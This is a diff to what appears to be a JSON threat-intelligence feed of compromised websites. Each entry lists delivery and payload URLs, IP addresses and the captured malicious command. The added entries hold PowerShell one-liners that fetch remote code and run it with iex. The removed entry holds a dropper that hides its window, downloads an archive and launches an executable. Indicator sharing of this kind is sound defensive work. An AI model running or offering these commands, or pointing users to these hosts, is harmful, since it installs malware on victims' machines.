@@ -1,5 +1,82 @@
 [
   {
+    "UrlDomain": "alexiayourpalmbeachrealtor.com",
+    "DeliveryUrl": [
+      "hotelcapodistella-elba.com"
+    ],
+    "PayloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "132.148.217.151"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmx6a80qj0be40omluvbnozja",
+    "ScannedAt": "2026-12-02T15:29:54.409000+00:00"
+  },
+  {
+    "UrlDomain": "whitedoorstudio.com",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer",
+      "base.gateway.tenderly.co"
+    ],
+    "PayloadUrl": [
+      "https://browse-gh-codes.beer/d09ec5f7a0c07923"
+    ],
+    "IP": [
+      "95.142.78.113"
+    ],
+    "Related": [
+      {
+        "Value": "https://base.gateway.tenderly.co",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browse-gh-codes.beer/d09ec5f7a0c07923'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browse-gh-codes.beer/d09ec5f7a0c07923"
+    ],
+    "ReportId": "cmx69bmwg0b1n0omlgc5bu5ue",
+    "ScannedAt": "2026-12-02T15:04:43.504000+00:00"
+  },
+  {
+    "UrlDomain": "fifthrock.in",
+    "DeliveryUrl": [
+      "hotelcapodistella-elba.com"
+    ],
+    "PayloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "92.249.46.81"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmx699vbc0ay90oml3g7qsnck",
+    "ScannedAt": "2026-12-02T15:03:21.081000+00:00"
+  },
+  {
     "UrlDomain": "stagingatria.dreamhosters.com",
     "DeliveryUrl": [
       "browse-gh-codes.beer",
@@ -11276,24 +11353,5 @@
     ],
     "ReportId": "cmwwazzqj0i870nmlxasb8r3g",
     "ScannedAt": "2026-11-25T15:53:57.691000+00:00"
-  },
-  {
-    "UrlDomain": "canakkaleweb-tasarim.cyou",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "172.67.147.92"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmww9msi40h9z0nmltnw91xnl",
-    "ScannedAt": "2026-11-25T15:15:42.220000+00:00"
   }
 ]
